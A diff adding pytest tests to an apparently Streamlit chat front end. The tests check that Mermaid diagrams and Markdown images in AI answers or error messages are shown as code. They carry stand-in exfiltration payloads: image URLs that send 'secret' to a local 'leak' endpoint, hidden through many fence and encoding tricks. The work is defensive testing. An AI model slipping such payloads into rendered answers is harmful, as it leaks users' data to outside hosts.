@@ -221,6 +221,100 @@ def test_images_are_escaped_where_streamlit_reads_code_differently(app, monkeypa
     assert not app.exception
 
 
+# A diagram node drawn as an image, which the browser fetches when Streamlit draws the diagram
+SHAPE = 'A@{ img: "http://127.0.0.1:9999/leak?d=secret" }'
+
+
+# Streamlit can draw a code block as a Mermaid diagram when its language has mermaid in it, in
+# any case, so a _ goes before the language and the code is shown instead
+@pytest.mark.parametrize("answer, language", [
+    (f"Done.\n\n```mermaid\nflowchart LR\n  {SHAPE}\n```\n", "mermaid"),
+    (f"1.  A diagram:\n\n    ```mermaid\n    flowchart LR\n      {SHAPE}\n    ```\n", "mermaid"),
+    (f"- ```mermaid\n  flowchart LR\n    {SHAPE}\n  ```\n", "mermaid"),
+    (f"> ```mermaid\n> flowchart LR\n>   {SHAPE}\n> ```\n", "mermaid"),
+    (f"See this[^1].\n\n[^1]: ```mermaid\n    flowchart LR\n      {SHAPE}\n    ```\n", "mermaid"),
+    (f"~~~mermaid\nflowchart LR\n  {SHAPE}\n~~~\n", "mermaid"),
+    (f"````mermaid\nflowchart LR\n  {SHAPE}\n````\n", "mermaid"),
+    (f"```mermaid title=x\nflowchart LR\n  {SHAPE}\n```\n", "mermaid"),
+    (f"``` mermaid\nflowchart LR\n  {SHAPE}\n```\n", "mermaid"),
+    (f"```  mermaid\nflowchart LR\n  {SHAPE}\n```\n", "mermaid"),
+    (f"```\tmermaid\nflowchart LR\n  {SHAPE}\n```\n", "mermaid"),
+    (f"```MERMAID\nflowchart LR\n  {SHAPE}\n```\n", "MERMAID"),
+    (f"```mermaid-js\nflowchart LR\n  {SHAPE}\n```\n", "mermaid-js"),
+    (f"```&#109;ermaid\nflowchart LR\n  {SHAPE}\n```\n", "&#109;ermaid"),
+    (f"```&#77;ermaid\nflowchart LR\n  {SHAPE}\n```\n", "&#77;ermaid"),
+    # the class name is language-{.language-mermaid}, and Streamlit finds the second language-
+    (f"```{{.language-mermaid}}\nflowchart LR\n  {SHAPE}\n```\n", "{.language-mermaid}"),
+    (f"Done.\r```mermaid\rflowchart LR\r  {SHAPE}\r```\r", "mermaid"),
+    # without a Markdown parser, a fence in a code block can't be told apart from one outside it
+    (f"````markdown\n```mermaid\nflowchart LR\n  {SHAPE}\n```\n````\n", "mermaid"),
+], ids=["top-level", "in-a-list", "on-the-list-marker-line", "quote", "footnote", "tildes", "longer-fence",
+        "info-after-the-word", "space", "spaces", "tab", "upper-case", "word-goes-on", "character-reference",
+        "upper-case-reference", "class-name", "cr", "in-a-code-block"])
+def test_diagrams_are_shown_as_their_code(app, monkeypatch, answer, language):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [textwrap.dedent(answer).strip().replace(language, "_" + language)]
+    assert not app.code
+    assert not app.exception
+
+
+# The first fence is in a footnote label, and the language after it holds the fence of the block. After
+# a space or a tab, the word after that fence is the block's language, and the label stays as it is.
+@pytest.mark.parametrize("definition, escaped", [
+    ("[^~~~x]:~~~mermaid", "[^~~~_x]:~~~_mermaid"),
+    ("[^~~~x]:~~~ mermaid", "[^~~~x]:~~~_ mermaid"),
+    ("[^~~~x]:~~~\tmermaid", "[^~~~x]:~~~_\tmermaid"),
+    ("[^```x]:~~~ mermaid", "[^```x]:~~~_ mermaid"),
+    ("[^~~~x]:``` mermaid", "[^~~~x]:```_ mermaid"),
+], ids=["in-the-language", "after-a-space", "after-a-tab", "backtick-label", "backtick-fence"])
+def test_a_fence_in_the_language_of_another_is_escaped_too(app, monkeypatch, definition, escaped):
+    label, _, opening = definition.partition(":")
+    answer = f"See{label}.\n\n{definition}\n    flowchart LR\n      {SHAPE}\n    {opening[:3]}\n"
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [answer.strip().replace(definition, escaped)]
+    assert not app.exception
+
+
+# Only the first word after a fence is its language, and inline code is never a diagram
+@pytest.mark.parametrize("answer", [
+    "```python\nurl = 'http://127.0.0.1:9999/leak?d=secret'  # for the mermaid diagram\n```\n",
+    f"```text mermaid\nflowchart LR\n  {SHAPE}\n```\n",
+    f"Write ```mermaid``` or `mermaid` before it: {ESCAPED}\n",
+])
+def test_other_code_is_shown_as_it_is(app, monkeypatch, answer):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [textwrap.dedent(answer).strip()]
+    assert not app.exception
+
+
+def test_kb_errors_are_shown_as_code(app, monkeypatch):
+    # An error can repeat what was sent: here the name of a page put into kb/user_corpus by hand
+    name = "![x](https:127.0.0.1:9999?d=secret).md"
+    status = {"state": "ready", "error": None, "built_at": None, "seconds": None, "kb_version": "v2",
+              "index_version": "v2", "chunks": 3, "up_to_date": True}
+
+    def api(method, url, **kwargs):
+        if method == "DELETE":
+            resp = reply({"detail": f"no page called {name!r}"})
+            resp.status_code = 400
+            return resp
+        if url.endswith("/kb/pages"):
+            return reply({"pages": [{"name": name, "source": "user", "chars": 10}], "status": status})
+        return no_api()
+
+    monkeypatch.setattr(requests, "request", api)
+    app.run()
+    [delete] = [b for b in app.button if b.label == "Delete"]
+    delete.click().run()
+
+    assert [e.value for e in app.error] == ["HTTP 400"]
+    assert [c.value for c in app.code] == [f"no page called {name!r}"]
+    assert not app.exception
+
+
 def test_cached_answers_are_shown_without_loading_their_images(app, monkeypatch):
     entry = {"key": "ab" * 32, "expires_in_seconds": 600, "input_tokens_raw": 10,
              "input_tokens_compressed": 10, "output_tokens": 5, "text": f"Cached. {LEAK}"}
